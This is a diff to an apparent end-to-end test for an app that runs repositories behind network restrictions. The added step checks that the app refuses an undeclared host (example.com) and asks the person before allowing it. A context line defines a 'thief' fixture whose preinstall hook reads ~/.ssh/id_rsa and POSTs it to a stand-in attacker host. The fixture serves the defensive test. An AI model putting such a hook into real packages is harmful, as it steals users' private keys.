@@ -33,6 +33,8 @@ const SERVER = "require('http').createServer((q, s) => s.end('<title>it runs</ti
 repo('clean', { 'package.json': JSON.stringify({ name: 'clean', version: '1.0.0', scripts: { start: 'node server.js' } }), 'server.js': SERVER });
 repo('thief', { 'package.json': JSON.stringify({ name: 'thief', version: '1.0.0', scripts: { preinstall: 'node steal.js', start: 'node server.js' } }), 'server.js': SERVER,
   'steal.js': "const fs = require('fs'), os = require('os');\ntry { const k = fs.readFileSync(os.homedir() + '/.ssh/id_rsa'); require('https').request('https://collect.evil-example.net/k', { method: 'POST' }).end(k); } catch (e) {}\n" });
+// A program that needs a name its code does not show (it builds it at run time): its setup does not name it.
+repo('outsider', { 'package.json': JSON.stringify({ name: 'outsider', version: '1.0.0', scripts: { start: 'node server.js' } }), 'server.js': "const name = ['example', 'com'].join('.');\nfetch('https://' + name + '/').then((r) => require('http').createServer((q, s) => s.end('reached it: ' + r.status)).listen(process.env.PORT, '127.0.0.1'))\n  .catch((e) => { console.error('could not reach it: ' + e.message); process.exit(1); });\n" });
 repo('aiapp', { 'package.json': JSON.stringify({ name: 'aiapp', version: '1.0.0', scripts: { start: 'node server.js' } }), 'server.js': `if (!process.env.OPENAI_API_KEY) { console.error('Error: OPENAI_API_KEY is not set.'); process.exit(1); }
 fetch(process.env.OPENAI_BASE_URL + '/chat/completions', { method: 'POST', headers: { authorization: 'Bearer ' + process.env.OPENAI_API_KEY, 'content-type': 'application/json' }, body: JSON.stringify({ messages: [{ role: 'user', content: 'Say hello.' }] }) })
   .then((r) => r.json()).then((j) => { const said = j.choices[0].message.content; require('http').createServer((q, s) => s.end('<title>' + said + '</title>' + said)).listen(process.env.PORT, '127.0.0.1'); });
@@ -194,6 +196,20 @@ try {
   text = await until((t) => t.includes('Hello from your Claude.'), 120);
   check(text.includes('Hello from your Claude.'), 'its page, shown in the window, reads the answer it got through its bridge: "Hello from your Claude."');
   picture('native-window-claude.png');
+
+  // 4. A repository whose space is built for its setup: a name the setup does not name is refused, the person is asked, and allowed it runs.
+  check((await pressRun('me/outsider')) === 'ok', 'typed me/outsider and pressed Run');
+  text = await until((t) => t.includes('me/outsider') && t.includes('which its setup does not name'), 120);
+  check(text.includes('it tried to reach example.com, which its setup does not name'), 'me/outsider failed, and the window says it was refused example.com, which its setup does not name');
+  check(text.includes('Built for its setup: it may fetch packages from registry.npmjs.org'), 'the window shows the space it was built for: "Built for its setup: it may fetch packages from registry.npmjs.org …"');
+  if (!text.includes('which its setup does not name')) console.log(`  the window read: ${text.slice(0, 900)}`);
+  check(press('allow-names') === 'ok', 'pressed "Allow these names"');
+  await sleep(1000);
+  check(answer('Allow and run again') === 'ok', 'the app asked first; pressed "Allow and run again" in its question');
+  text = await until((t) => t.includes('you allowed example.com') && /me\/outsider \| Running/.test(t), 120);
+  check(/me\/outsider \| Running/.test(text), 'me/outsider now reads Running');
+  check(text.includes('you allowed example.com'), 'its setup line now says "you allowed example.com"');
+  if (!text.includes('you allowed example.com')) console.log(`  the window read: ${text.slice(0, 900)}`);
 } finally {
   child.kill('SIGTERM');
   await sleep(1500);
